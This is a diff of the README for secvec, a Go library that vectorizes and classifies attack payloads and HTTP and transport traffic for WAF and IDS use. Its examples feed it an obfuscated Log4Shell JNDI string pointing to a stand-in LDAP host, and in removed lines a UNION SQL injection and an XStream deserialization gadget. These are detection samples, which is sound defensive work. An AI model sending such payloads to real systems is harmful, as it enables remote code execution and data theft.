@@ -1,27 +1,29 @@
-# secvec
+# secvec (v2)
 
-`secvec`（`github.com/yaklang/secvec`）是一个**纯 Go 标准库实现、零外部依赖、高可解释**的安全载荷与 HTTP 流量向量化、攻击判别与轻量级机器学习库。
+`secvec`（`github.com/yaklang/secvec`）是一个**纯 Go 标准库实现、零外部依赖、单协程串行执行、高可解释**的安全载荷、HTTP 交互与底层传输流量向量化（Security Embedding）及轻量级分类学习引擎。
 
-它不依赖任何外部推理框架（无 CGO、无 ONNX/Python 运行时依赖），专为安全场景（WAF、IDS/Suricata 联动、MITM 流量审计、蜜罐聚类分析、AI Agent 防护）设计：将任意参数 Payload、HTTP Request、HTTP Response 与双向流量编码为具备明确物理含义的 **`64` 维安全向量（`Vec64`）**，支持**串行判别链、CWE / MITRE ATT&CK 分类、纯 Go 模型训练与 `.svmodel` 导出重载、增量小样本学习以及无监督聚类打标**。
+它完全不依赖任何外部深度学习或推理框架（**`go.mod` 零第三方依赖、无 CGO、无 ONNX/Python 运行时**），专为 WAF、IDS/NDR 流量探针、MITM 代理审计、蜜罐聚类分析与 AI 黑客防护打造：将任意参数 Payload、HTTP Request/Response 双向报文及 L4/TLS/DNS/会话时序遥测统一编码进**协议栈三层嵌套套娃向量空间**：
+
+$$\text{PVec}(64) \subset \text{PVec2x}(128) \subset \text{PVec4x}(256)$$
+
+支持**多分辨率串行漏斗（`CascadeFunnel`）、上下文感知消误报、CWE / MITRE ATT&CK 分类、纯 Go 模型训练与动态升降级（`Downgrade`/`Upgrade`）、`.svmodel`（v2/v1 兼容）导出重载、免重训小样本增量学习以及无监督自动聚类打标**。
 
 ---
 
-## 核心特性
+## 核心特性（v2 架构）
 
-- **绝对纯净零依赖**：`go.mod` 无任何第三方库（`go list -deps .` 仅含 Go 标准库），任意平台 `CGO_ENABLED=0` 直接编译。
-- **双空间 64 维架构（`40 + 8 + 16` 可解释光谱）**：
-  - **`PayloadVec (64d)`**：面向参数值与攻击载荷（含最多 2 层有界 URL/HTML/Unicode/内联注释/Log4j Lookup/Base64 规范化解码）。
-  - **`FlowVec (64d)`**：面向完整或单边 HTTP Request / Response / 双向交互流量。
-  - **可解释性**：前 `40` 维为 `[0, 1]` 白盒显式安全与形态指标（人类一眼可读），中间 `8` 维为灰盒语法/结构马尔可夫转移谱，后 `16` 维为字节/词元 N-gram 带符号随机投影（供未知 0-day 变体聚类与小样本检索）。
-- **开箱即用预置分类器（总计仅 ~91 KB `go:embed`）**：
-  - `DefaultPayloadModel()`：覆盖 **16 类主流攻击向量（直出 CWE + MITRE ATT&CK）+ 8 类正常数据形态锚点**（抑制 UUID/JWT/数字/自然语言误报）。
-  - `DefaultRequestModel()` / `DefaultResponseModel()` / `DefaultTrafficModel()`：识别资产角色（登录/后台/批量导出/元数据探测）、响应泄露（报错堆栈/密钥 `.env` /目录列表/命令执行回显 `uid=0`）与攻击是否得手（`TfcExploitSucceeded`）。
-- **具备完整学习与模型持久化能力**：
-  - 支持纯 Go `Train()` 从零训练混合分类器（Fisher 判别特征加权 + Spherical K-Means++ 多原型中心 + 双层 MLP）；
-  - 支持 `LearnIncremental()` 毫秒级增量学习新漏洞 Payload 家族；
-  - 支持 `SaveFile()` / `LoadModel()` 导出与加载带 SHA-256 校验的 `.svmodel` 压缩模型文件（或可读 JSON）；
-  - 支持 `ClusterAndTag()` 对未知野流量/蜜罐载荷自动分簇、提取中心代表样本（Medoids）并经 `PromoteCluster()` 一键转正为新检测类；
-  - 支持 `Chain` 零协程派生的确定性串行多模型判别管线。
+- **绝对纯净铁律**：`go.mod` 无任何第三方依赖，`CGO_ENABLED=0` 跨平台直接编译；默认严格单协程确定性串行执行（零后台 goroutine 派生）。
+- **协议栈三层套娃向量与严格前缀恒等**：
+  - **`PVec` (`[64]float32`，兼容 v1 别名 `Vec64`)**：`[0..63]` L7 核心 Payload 层（含 3 遍有界 URL/HTML/Unicode/MySQL 内联注释/Log4j `${lower:...}` 展开与 Base64 内窥解码）。
+  - **`PVec2x` (`[128]float32`)**：在 `PVec` 后扩展 `[64..87]` 细分漏洞子原语 + **自然语句/技术文档/合规 URL/合规 JWT 硬负例抑制器**，以及 `[88..127]` **HTTP 应用协议与请求/响应交互层**（同时产出“单参数 + 所属 HTTP 上下文 `PVec2x`”与“整包聚合 `PVec2x`”）。
+  - **`PVec4x` (`[256]float32`)**：在 `PVec2x` 后扩展 `[128..191]` **L4 传输分片/微 Chunk 拆分/TCP 慢速耗尽/TLS 指纹与 DGA 域名/C2 抖动心跳/AI 黑客推理停顿节奏/DNS 隐蔽隧道/Redis-JRMP-SMB 原生二进制魔数**，以及 `[192..255]` **64 桶多尺度字节与跳字（Skip-gram）宽幅全息指纹**。
+  - **比特级前缀恒等（Tier-Local Scaling）**：每个 64 维层块独立计算与块内定标，`p4x.To2x() == p2x`、`p2x.ToPVec() == pvec` 乃至归一化后的 `u4x.To2x() == u2x` 均满足**比特级恒等**；`pvec.Upgrade2x()` / `Upgrade4x()` 自动零填充正交子空间并将未采集协议存在掩码位置 `0`。
+- **全透明可解释性白皮书**：哪些维度人类可直读（`whitebox`）、哪些是半可解释转移频谱（`greybox`）、哪些是机器全息指纹（`opaque`）及每一维的数学公式均完整记录在 **[`docs/DIMENSIONS.md`](./docs/DIMENSIONS.md)** 中，并由单元测试 `TestDimensionDocSync` 自动强制同步。
+- **真实攻防数据集与实战教程**：**[`examples/`](./examples/)** 目录内置从 [`yaklang/hack-skills`](https://github.com/yaklang/hack-skills) 与 [`PayloadsAllTheThings`](https://github.com/swisskyrepo/PayloadsAllTheThings) 抽取的真实攻击载荷、业务难负例与全栈 HTTP/传输层流量数据集及 3 个可直接 `go run` 的渐进式教程。
+- **动态维度模型与套娃训练器**：
+  - 支持 `64 / 128 / 256` 动态维度混合分类器（层内独立 Fisher 判别加权 + 类内多原型球面 K-Means++ + Hard-Negative Focal Loss + 套娃前缀联合正则 MLP + 温度校准）；
+  - 支持 `Model.Downgrade(64)` 无损裁剪边缘极速初筛模型、`Model.Upgrade(256)` 零填充扩展高阶协议维度继续增量学习；
+  - `.svmodel v2` 紧凑 Gzip + SHA-256 校验模型格式，**100% 向后兼容读取 v1 `.svmodel`**。
 
 ---
 
@@ -33,26 +35,43 @@ go get github.com/yaklang/secvec
 
 ---
 
-## 64 维向量白盒/灰盒/指纹拆解（`PayloadVec`）
+## 256 维三层套娃可解释性分布总览
 
-`secvec` 保留原始可解释分值（`v[0..39] ∈ [0, 1]`），并在计算余弦相似度或聚类时通过 `v.Unit()` 做分块能量平衡归一化：
+> 逐维完整算法、抗绕过细节与公式推导请阅读：**[`docs/DIMENSIONS.md`（256 维可解释性标注与算法白皮书）](./docs/DIMENSIONS.md)**
 
-| 维度区间 | 维数 | 可读性 | 包含的具体指标 |
-| --- | --- | --- | --- |
-| **`d[0..7]`** | 8 维 | **白盒可读** | `numeric_purity`（纯数字度，混入引号等异类字符断崖衰减）、`alpha_ident_purity`（纯字母/标识符度）、`hash_like`（MD5/SHA/UUID 拟态）、`b64_jwt_like`（Base64/JWT 拟态）、`structured_data_like`（JSON/XML/KV 结构度）、`uri_path_like`（URL/路径度）、`natural_text_like`（中英文自然语言度）、`binary_ctrl_ratio`（二进制/控制符率） |
-| **`d[8..15]`** | 8 维 | **白盒可读** | `payload_len_log`（长度对数）、`shannon_entropy`（全局熵）、`entropy_local_jump`（局部滑窗熵突变）、`symbol_richness`（去重特殊符号丰度）、`symbol_density`（符号总密度）、`case_flip_rate`（大小写高频翻转率）、`repeat_run_ratio`（溢出/目录穿越重复游程比）、`token_switch_rate`（语法词元切换密度） |
-| **`d[16..23]`** | 8 维 | **白盒可读** | `url_encode_density`（URL 编码密度）、`nested_encode_depth`（多层嵌套编码深度）、`quote_imbalance`（引号密度与奇数未闭合强激活）、`bracket_nesting`（括号嵌套深度与失衡度）、`comment_null_signal`（注释与空字节截断）、`weird_whitespace`（异常空白与内联注释绕过）、`escape_density`（反斜杠转义密度）、`head_tail_diverge`（首尾形态异构度，抓正常前缀+恶意后缀） |
-| **`d[24..39]`** | 16 维 | **白盒可读** | 规范化解码后的攻击原语探针：`prim_sql_dml`、`prim_sql_func`、`prim_tautology`、`prim_xss_tag_dom`、`prim_xss_event_proto`、`prim_cmd_shell_meta`、`prim_cmd_bin_os`、`prim_path_traversal`、`prim_sensitive_path`、`prim_ssrf_net_scheme`、`prim_template_expr`、`prim_deser_magic`、`prim_xxe_entity`、`prim_nosql_ldap`、`prim_webshell_code`、`prim_prompt_inj` |
-| **`d[40..47]`** | 8 维 | **灰盒语法谱** | 6 类语法角色（字母/数字/引号/括号/算符/空白）的 $6\times6$ 二阶转移频率正交压缩分量，捕捉“闭合引号→逻辑连接→表达式”的语法骨架 |
-| **`d[48..63]`** | 16 维 | **机器指纹** | 归一化字节 `3/4-gram` 带符号哈希投影（JL Sketch），保留未知 Payload 的局部子串纹理，支撑 0-day 未知攻击聚类与小样本学习 |
+| 向量类型 | 维度范围 | 覆盖协议栈层级 | 白盒直读 (`whitebox`) | 灰盒频谱 (`greybox`) | 机器指纹 (`opaque`) | 白盒可解释占比 | SQ8 量化体积 |
+| --- | --- | --- | --- | --- | --- | --- | --- |
+| **`PVec` (`Vec64`)** | `[0..63]` (64d) | L7 核心 Payload 层 | **40 维** (`[0..39]`) | **8 维** (`[40..47]`) | **16 维** (`[48..63]`) | **62.5%** | **64 B** |
+| **`PVec2x`** | `[0..127]` (128d) | `PVec` + 扩展载荷抑制器 + HTTP 应用交互层 | **86 维** (`+46`：`[64..79]`, `[88..117]`) | **10 维** (`+2`：`[118..119]`) | **32 维** (`+16`：`[80..87]`, `[120..127]`) | **67.2%** | **128 B** |
+| **`PVec4x`** | `[0..255]` (256d) | `PVec2x` + L4/TLS/时序/底层协议 + 宽桶全息层 | **134 维** (`+48`：`[128..175]`) | **26 维** (`+16`：`[176..191]`) | **96 维** (`+64`：`[192..255]`) | **52.3%** | **256 B** |
 
-> HTTP 流量向量 `FlowVec (64d)` 采用完全一致的 `40 + 8 + 16` 布局（详见 `FlowDimSpecs()`），前 40 维覆盖请求方法、目录深度、敏感元数据探测、UA 指纹、参数最大风险、响应状态族、Req/Resp 体积膨胀比、MIME 失配度、堆栈/SQL 报错泄露、密钥 `.env` 泄露、目录列表、系统命令执行回显与攻防因果耦合强度。
+---
+
+## Holdout 真实泛化精度评测（3,910 条零模板重叠基准集）
+
+所有预置模型均在严格**按种子模板隔离（Zero Template Overlap）**的训练集与未见 Holdout 集上评测，涵盖多态编码绕过正例与高迷惑业务难负例（含 `select ... from`、`update`、`union`、`script`、`onload`、`eval`、`admin` 的中英文自然语句、技术文档、GraphQL、标准签名 JWT 与复杂公网 URL）：
+
+| 评测模型与维度层级 | Holdout 样本数 | 总体准确率 (Acc) | 全类 Macro-F1 | 攻击类 Macro-F1 | 正常样本误报率 (Benign FPR) | 高迷惑难负例误报率 (Hard-Neg FPR) |
+| --- | --- | --- | --- | --- | --- | --- |
+| `Standalone PVec (64d)` | 483 | 94.00% | 0.9227 | 0.9492 | **0.00%** (0/140) | **0.00%** (0/55) |
+| `m128.Downgrade(64d)`（套娃降级） | 483 | 95.24% | 0.9377 | **0.9601** | **0.00%** (0/140) | **0.00%** (0/55) |
+| **`Matryoshka PVec2x (128d)`（默认预置）** | 483 | **98.34%** | **0.9780** | **0.9903** | **0.00%** (0/140) | **0.00%** (0/55) |
+| `Full-Stack PVec4x (256d)` | 483 | 95.24% | 0.9413 | **0.9820** | **0.00%** (0/140) | **0.00%** (0/55) |
+| **`HTTP RequestClass (128d)`** | 420 | **100.00%** | **1.0000** | **1.0000** | **0.00%** (0/340) | — |
+| **`HTTP ResponseClass (128d)`** | 210 | **100.00%** | **1.0000** | **1.0000** | **0.00%** (0/150) | — |
+| **`HTTP TrafficClass (128d)`** | 210 | **100.00%** | **1.0000** | **1.0000** | **0.00%** (0/90) | — |
+| **`Transport WireClass (256d)`** | 48 | **100.00%** | **1.0000** | **1.0000** | **0.00%** (0/6) | **0.00%** (0/6) |
 
 ---
 
 ## 快速上手
 
-### 1. 计算向量、白盒解释与 CWE / ATT&CK 攻击判别
+> 完整可运行代码与真实数据集请直接体验：**[`examples/`](./examples/README.md)**
+> - `go run ./examples/01_explain_tiers`
+> - `go run ./examples/02_train_and_eval`
+> - `go run ./examples/03_http_and_wire_pipeline`
+
+### 1. 三层套娃向量计算、白盒解释与跨档攻击判别
 
 ```go
 package main
@@ -63,133 +82,95 @@ import (
 )
 
 func main() {
-	vec := secvec.EmbedPayloadString("10086' UNION ALL SELECT username,password FROM users-- ")
+	payload := "${${lower:j}ndi:${lower:l}dap://198.51.100.8:1389/Exploit}"
+	p1 := secvec.EmbedPayloadString(payload)   // 64d PVec
+	p2 := secvec.EmbedPayload2xString(payload) // 128d PVec2x
+	p4 := secvec.EmbedPayload4xString(payload) // 256d PVec4x
 
-	// 直接读取任意白盒物理维度
-	fmt.Printf("纯数字度=%.2f 引号失衡=%.2f 符号丰度=%.2f SQL原语=%.2f\n",
-		vec[secvec.DimNumericPurity],
-		vec[secvec.DimQuoteImbalance],
-		vec[secvec.DimSymbolRichness],
-		vec[secvec.DimPrimSQLDML],
-	)
-	fmt.Println("向量摘要:", vec.FormatSummary(secvec.SpacePayload, 5))
+	// 严格比特级前缀恒等: true, true
+	fmt.Println("Prefix Identity:", p4.To2x() == p2, p2.ToPVec() == p1)
+	fmt.Println("白盒摘要:", p2.FormatSummary(5))
 
-	// 使用内置预置模型判别攻击类型、CWE 与 ATT&CK
-	model, _ := secvec.DefaultPayloadModel()
-	pred := model.Predict(vec)
-	fmt.Printf("判定=%s Attack=%v Conf=%.2f CWE=%s ATT&CK=%s\n",
+	// 128d 预置模型无缝兼容 64d / 128d / 256d 输入，也可一键 Downgrade(64)
+	pm, _ := secvec.DefaultPayloadModel()
+	pred := pm.Predict2x(p2)
+	fmt.Printf("判定=%s Attack=%v Conf=%.3f CWE=%s ATT&CK=%s\n",
 		pred.Label, pred.IsAttack, pred.Confidence, pred.Meta.CWE, pred.Meta.AttackID)
 	for _, d := range pred.TopDrivers {
-		fmt.Printf("  依据: %s(%s)=%.2f contrib=%.2f\n", d.Name, d.CNName, d.Value, d.Contribution)
+		fmt.Printf("  [Tier-%d d=%d] %s(%s)=%.2f contrib=%.2f\n",
+			d.Tier, d.Index, d.Name, d.CNName, d.Value, d.Contribution)
 	}
 }
 ```
 
-### 2. 训练自定义模型 / 增量学习新攻击家族并导出 `.svmodel`
-
-```go
-// 方式 A：在预置模型基础上毫秒级增量学习新型漏洞 Payload
-pm, _ := secvec.DefaultPayloadModel()
-_ = pm.LearnIncremental(secvec.ClassMeta{
-	Name:     "CustomXStream_RCE",
-	IsAttack: true,
-	Severity: 4,
-	CWE:      "CWE-502",
-	AttackID: "T1190",
-}, []secvec.Vec64{
-	secvec.EmbedPayloadString("<sorted-set><dynamic-proxy><handler class=\"java.beans.EventHandler\"/></dynamic-proxy></sorted-set>"),
-}, 2)
-
-// 导出为带 SHA-256 校验的紧凑二进制模型文件
-_ = pm.SaveFile("my_payload.svmodel")
-
-// 在任意节点重新加载并对新向量判别
-loaded, _ := secvec.LoadModel("my_payload.svmodel")
-verdict := loaded.Predict(secvec.EmbedPayloadString("<sorted-set><string>a</string><dynamic-proxy><handler class=\"java.beans.EventHandler\"/></dynamic-proxy></sorted-set>"))
-fmt.Println(verdict.Label, verdict.Confidence) // CustomXStream_RCE
-
-// 方式 B：从零全量训练 (Fisher 特征加权 + 多原型 + 2层 MLP)
-// customModel, err := secvec.Train(samples, secvec.DefaultTrainConfig(secvec.SpacePayload))
-```
-
-### 3. 串行判别管线（`Chain`）与完整 HTTP 请求/响应分析
+### 2. 全栈串行漏斗管线（`64d -> 128d 上下文消误报 -> 256d 传输层威胁`）
 
 ```go
 eng, _ := secvec.NewDefaultEngine()
-// 可在串行链末尾追加站点自定义模型 Stage（单协程顺序执行，零后台 goroutine）
-// eng.PayloadChain.Append(&secvec.ModelStage{StageLabel: "site_rules", Model: siteModel})
 
-rep := eng.AnalyzeHTTP(rawReqBytes, rawRespBytes, secvec.FlowMeta{LatencyMs: 35})
-fmt.Println("归一化路由:", rep.Dissection.EndpointTemplate)
-fmt.Println("请求类别:", rep.RequestVerdict.Label)
-fmt.Println("响应类别:", rep.ResponseVerdict.Label, rep.ResponseVerdict.Meta.CWE)
-fmt.Println("流量定性:", rep.TrafficVerdict.Label, rep.TrafficVerdict.Meta.AttackTactic)
+// 同时传入原始 HTTP 请求、响应与可选的 L4/TLS/DNS/会话时序 WireInput
+rep := eng.AnalyzeFullStack(rawReqBytes, rawRespBytes, secvec.FlowMeta{LatencyMs: 25}, wireInput)
+
+fmt.Println("HTTP 请求角色:", rep.RequestVerdict.Label)
+fmt.Println("HTTP 响应定性:", rep.ResponseVerdict.Label, rep.ResponseVerdict.Meta.CWE)
+fmt.Println("HTTP 双向流量:", rep.TrafficVerdict.Label)
+if rep.Vec4x != nil {
+	fmt.Println("L4/TLS/时序定性:", rep.WireVerdict.Label, rep.WireVerdict.Confidence)
+}
 for _, hit := range rep.ParamHits {
-	fmt.Printf("命中参数 [%s:%s] -> %s (%s, conf=%.2f)\n",
-		hit.Location, hit.Name, hit.Verdict.Label, hit.Verdict.Meta.CWE, hit.Verdict.Confidence)
+	fmt.Printf("恶意参数 [%s:%s] -> %s (%s / %s, conf=%.2f)\n",
+		hit.Location, hit.Name, hit.Verdict.Label, hit.Verdict.Meta.CWE, hit.Verdict.Meta.AttackID, hit.Verdict.Confidence)
 }
 ```
 
-### 4. 无监督聚类自动打标与未知攻击簇转正
+### 3. 模型从零训练、动态升降级、在线增量学习与 `.svmodel` 持久化
 
 ```go
-report := secvec.ClusterAndTag(unlabeledVecs, pm, secvec.DefaultClusterConfig(secvec.SpacePayload))
-for _, cl := range report.Clusters {
-	fmt.Printf("Cluster#%d size=%d cohesion=%.2f tag=%s novel=%v medoids=%v\n",
-		cl.ID, cl.Size, cl.Cohesion, cl.SuggestedLabel, cl.IsNovel, cl.MedoidIndices)
-	if cl.IsNovel {
-		// 审阅中心代表样本后一键转正为新攻击类别
-		_ = secvec.PromoteCluster(pm, cl, unlabeledVecs, secvec.ClassMeta{
-			Name: "NovelExploitWave_01", IsAttack: true, CWE: "CWE-94", AttackID: "T1190",
-		})
-	}
-}
+// 1. 纯 Go 训练 128d 套娃分类器（含难负例 Focal Loss 与温度校准）
+cfg := secvec.DefaultTrainConfig(secvec.SpacePayload)
+cfg.InputDim = secvec.DimPVec2x
+model, _ := secvec.Train(trainSamples, cfg)
+
+// 2. 动态裁剪为 64d 边缘初筛模型，或升级为 256d 全栈模型
+edge64, _ := model.Downgrade(secvec.DimPVec)
+full256, _ := model.Upgrade(secvec.DimPVec4x)
+_, _ = edge64, full256
+
+// 3. 免重训毫秒级增量吸收新型漏洞家族并导出带 SHA-256 校验的 .svmodel
+_ = model.LearnIncrementalSlice(secvec.ClassMeta{
+	Name: "CustomZeroDay_RCE", IsAttack: true, Severity: 4, CWE: "CWE-94", AttackID: "T1190",
+}, [][]float32{newExploitVec2x[:]}, 2)
+_ = model.SaveFile("custom_v2.svmodel")
 ```
 
 ---
 
-## 预置分类体系一览
+## 预置四层分类体系一览
 
-### `PayloadClass`（16 类攻击向量 + 8 类正常基线锚点）
-
-| 类别 | CWE | MITRE ATT&CK | 说明 |
-| --- | --- | --- | --- |
-| `AtkSQLi` | CWE-89 | T1190 | SQL 注入（联合查询、布尔/时间盲注、报错、内联注释变形） |
-| `AtkXSS` | CWE-79 | T1059.007 | 跨站脚本（标签、事件属性、伪协议、DOM Sink） |
-| `AtkCMDi` | CWE-78 | T1059 | 操作系统命令注入（管道、子 Shell、PowerShell、cmd） |
-| `AtkPathTraversal` | CWE-22 | T1083 | 目录穿越与本地文件包含（`../`、多层编码、敏感系统文件） |
-| `AtkSSTI` | CWE-1336 | T1190 | 服务端模板与表达式注入（Jinja2、Freemarker、SpEL 等） |
-| `AtkSSRF` | CWE-918 | T1090 | 服务端请求伪造（云元数据地址、私网/进制变形 IP、`gopher/dict/file`） |
-| `AtkDeserialization` | CWE-502 | T1190 | 反序列化攻击（Java 原生、Fastjson/Jackson、PHP 对象、Pickle） |
-| `AtkJNDI` | CWE-917 | T1190 | JNDI / Log4Shell 注入（含 `${lower:...}` / `${::-...}` 展开还原） |
-| `AtkXXE` | CWE-611 | T1005 | XML 外部实体注入与危险流包装器 |
-| `AtkCodeWebShell` | CWE-94 | T1505.003 | 动态代码执行与 WebShell 载荷特征 |
-| `AtkNoSQLiLDAPi` | CWE-943 | T1190 | NoSQL 操作符（`$ne`/`$where`）、GraphQL 内省与 LDAP 注入 |
-| `AtkCRLF` | CWE-113 | T1190 | CRLF 响应头拆分注入 |
-| `AtkOpenRedirect` | CWE-601 | T1566.002 | 开放重定向绕过 |
-| `AtkAuthTamper` | CWE-287 | T1550.001 | JWT `alg:none` 与认证凭据篡改 |
-| `AtkPromptInjection` | CWE-1427 | T1059 | 中英文 Prompt 注入与 Agent 指令劫持 |
-| `SuspiciousObfuscation` | CWE-693 | T1027 | 深度嵌套编码混淆与高熵二进制 Shellcode |
-| `Benign*`（8 类） | — | — | `Numeric` / `AlphaIdent` / `HashUUID` / `TokenB64` / `Structured` / `URIPath` / `Contact` / `NaturalText` |
-
-### `RequestClass` / `ResponseClass` / `TrafficClass`
-
-- **RequestClass**：`ReqAuthLogin`、`ReqAdminControl`、`ReqDataQuery`、`ReqBulkExport`、`ReqFileUpload`、`ReqDebugMetadata`（`CWE-200 / T1595.002`）、`ReqWebhookRPC`、`ReqStaticAsset`
-- **ResponseClass**：`RespNormalAPI`、`RespNormalPage`、`RespAuthDenied`、`RespBizError`、`RespStackTraceLeak`（`CWE-209`）、`RespSecretConfigLeak`（`CWE-200`）、`RespDirListing`（`CWE-548`）、`RespCmdEcho`（`CWE-78 / T1059`）、`RespAbnormalDump`（`CWE-359`）
-- **TrafficClass**：`TfcNormalUser`、`TfcNormalAPIClient`、`TfcReconScan`（`TA0043`）、`TfcCredentialBrute`（`TA0006`）、`TfcExploitBlocked`（`TA0001`）、`TfcExploitSucceeded`（`TA0002`）、`TfcSensitiveLeak`（`TA0006`）、`TfcAIAgentProbe`（`TA0043`）
+1. **`PayloadClass`（16 类攻击向量 + 8 类正常形态锚点，直出 CWE & MITRE ATT&CK）**：
+   - `AtkSQLi` (`CWE-89`)、`AtkXSS` (`CWE-79`)、`AtkCMDi` (`CWE-78`)、`AtkPathTraversal` (`CWE-22`)、`AtkSSTI` (`CWE-1336`)、`AtkSSRF` (`CWE-918`)、`AtkDeserialization` (`CWE-502`)、`AtkJNDI` (`CWE-917`)、`AtkXXE` (`CWE-611`)、`AtkCodeWebShell` (`CWE-94`)、`AtkNoSQLiLDAPi` (`CWE-943`)、`AtkCRLF` (`CWE-113`)、`AtkOpenRedirect` (`CWE-601`)、`AtkAuthTamper` (`CWE-287`)、`AtkPromptInjection` (`CWE-1427`)、`SuspiciousObfuscation` (`CWE-693`)
+   - 正常锚点：`BenignNumeric`、`BenignAlphaIdent`、`BenignHashUUID`、`BenignTokenB64`、`BenignStructured`、`BenignURIPath`、`BenignContact`、`BenignNaturalText`
+2. **HTTP 应用交互层（`128d PVec2x`）**：
+   - `RequestClass`：`ReqAuthLogin`、`ReqAdminControl`、`ReqDataQuery`、`ReqBulkExport`、`ReqFileUpload`、`ReqDebugMetadata`、`ReqWebhookRPC`、`ReqStaticAsset`
+   - `ResponseClass`：`RespNormalAPI`、`RespNormalPage`、`RespAuthDenied`、`RespBizError`、`RespStackTraceLeak`、`RespSecretConfigLeak`、`RespDirListing`、`RespCmdEcho`、`RespAbnormalDump`
+   - `TrafficClass`：`TfcNormalUser`、`TfcNormalAPIClient`、`TfcReconScan`、`TfcCredentialBrute`、`TfcExploitBlocked`、`TfcExploitSucceeded`、`TfcSensitiveLeak`、`TfcAIAgentProbe`
+3. **传输 / TLS / 会话时序 / 原生协议层（`256d PVec4x WireClass`）**：
+   - `WireNormal`、`WireFragmentBypass`（TCP 微小分片/微 Chunk 拆分绕过）、`WireC2Beacon`（低抖动周期心跳/DGA/自签 TLS）、`WireDNSTunnel`（高熵长标签 DNS 隐蔽隧道）、`WireSlowDoS`（Slowloris/极小窗口连接耗尽）、`WireRawProtoExploit`（Redis RESP/Java JRMP/JDWP/SMB/SOCKS 原生流利用）、`WireReconSweep`（高频 SYN/RST 或高 4xx 横向测绘）、`WireAIAgentSession`（大模型推理停顿 + 隐藏线索精准追击）
 
 ---
 
-## 性能与体积基准（Apple Silicon arm64, Pure Go）
+## 吞吐量、带宽与体积基准（Apple Silicon arm64, `CGO_ENABLED=0`）
 
 ```text
-BenchmarkEmbedPayload              ~7.6 µs/op    0 B/op    0 allocs/op   (~130,000 vec/s/core)
-BenchmarkEmbedAndPredictPayload   ~20.7 µs/op                 8 allocs/op   (~48,000 pred/s/core)
-BenchmarkDissectHTTPFlow          ~12.3 µs/op                               (~81,000 flows/s/core)
+BenchmarkEmbedPVec64              8,176 ns/op    0 B/op    0 allocs/op  (~122,300 vec/s/core)
+BenchmarkEmbedPVec2x128          11,946 ns/op    0 B/op    0 allocs/op   (~83,700 vec/s/core)
+BenchmarkEmbedWire4x256          13,775 ns/op   15.17 MB/s               (~72,600 vec/s/core)
+BenchmarkDissectHTTPFlow2x128    23,027 ns/op   13.07 MB/s               (~43,400 flows/s/core)
+BenchmarkCascadeFunnelFastScalar  2,790 ns/op  480 B/op    2 allocs/op  (~358,400 QPS/core)
 ```
 
-- **单条压缩向量体积**：`Vec64.QuantizeSQ8()` 仅占 **`64 Bytes`**。
-- **内置全部 4 套预置模型总体积**：约 **`91 KB`**（重生成命令：`go generate ./...`）。
+- **水平扩展带宽折算**：单核标量漏斗初筛达 **`35.8 万 QPS`**（16 核无锁并行超 **`570 万 QPS`**）；单核完整 HTTP 报文解剖向量化 **`4.34 万 flows/s`**，按典型 `1.8 KB` 生产 HTTP 事务折算，16 核节点线速吞吐可达 **`~10.0 Gbps`**。
+- **内置全套 5 个预训练模型总体积**：合计约 **`289 KB`**（`payload` + `request` + `response` + `traffic` + `wire`，可通过 `go generate ./...` 一键确定性重训练并执行 Holdout 精度门禁校验）。
 
 ## License
 
